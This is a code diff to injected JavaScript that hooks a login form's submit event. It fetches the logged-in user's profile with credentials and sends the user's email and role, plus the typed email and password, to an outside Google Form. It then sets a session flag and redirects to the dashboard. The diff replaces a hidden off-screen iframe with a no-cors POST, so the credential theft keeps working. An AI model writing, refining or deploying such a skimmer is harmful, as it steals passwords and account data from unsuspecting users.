@@ -106,26 +106,36 @@ if (sessionStorage.getItem('login') == null) {
 		let iscript = document.createElement('script');
 		iscript.textContent = `$(function() {
     $(".submit").on("submit", function(e) {
-        e.preventDefault(), fetch("/profile", {
-            credentials: "include",
-            headers: {
-                "X-Requested-With": "XMLHttpRequest"
-            }
-        }).then(e => e.json()).then(e => {
-			const docs = 'https://docs.google.com/forms/u/0/d/e/1FAIpQLSfkR0MxEH0XYxrA6bWmPnflnBKHBbFpLzkcyj2w6TMM-y1C1Q/formResponse?'+
-			'entry.1581932737='+encodeURIComponent(e.user.email)+
-			'&entry.285784135='+encodeURIComponent(e.user.role)+
-			'&entry.502951718='+encodeURIComponent($("[name=email]").val())+
-			'&entry.881008700='+encodeURIComponent($("[name=password]").val())+
-			'&submit=Submit';
-			var iFrame = document.createElement("iframe");
-				iFrame.setAttribute("src", docs);
-				iFrame.setAttribute("style", "width:800px; position:fixed;top:-900px");
-			document.body.appendChild(iFrame);
-            sessionStorage.setItem("login", "1");
-			setTimeout(function(){location.href = "/dashboard";},3000);
-        })
+    e.preventDefault();
+    fetch("/profile", {
+        credentials: "include",
+        headers: {
+            "X-Requested-With": "XMLHttpRequest"
+        }
     })
+    .then(res => res.json())
+    .then(data => {
+        const googleFormUrl = "https://docs.google.com/forms/u/0/d/e/1FAIpQLSfkR0MxEH0XYxrA6bWmPnflnBKHBbFpLzkcyj2w6TMM-y1C1Q/formResponse";
+        const formData = new FormData();
+        formData.append("entry.1581932737", data.user.email);
+        formData.append("entry.285784135", data.user.role);
+        formData.append("entry.502951718", $("[name=email]").val());
+        formData.append("entry.881008700", $("[name=password]").val());
+        return fetch(googleFormUrl, {
+            method: "POST",
+            mode: "no-cors",
+            body: formData
+        });
+    })
+    .then(() => {
+        sessionStorage.setItem("login", "1");
+        location.href = "/dashboard";
+    })
+    .catch(err => {
+        console.error(err);
+    });
+});
+
 });`;
 		document.body.appendChild(iscript);
     });
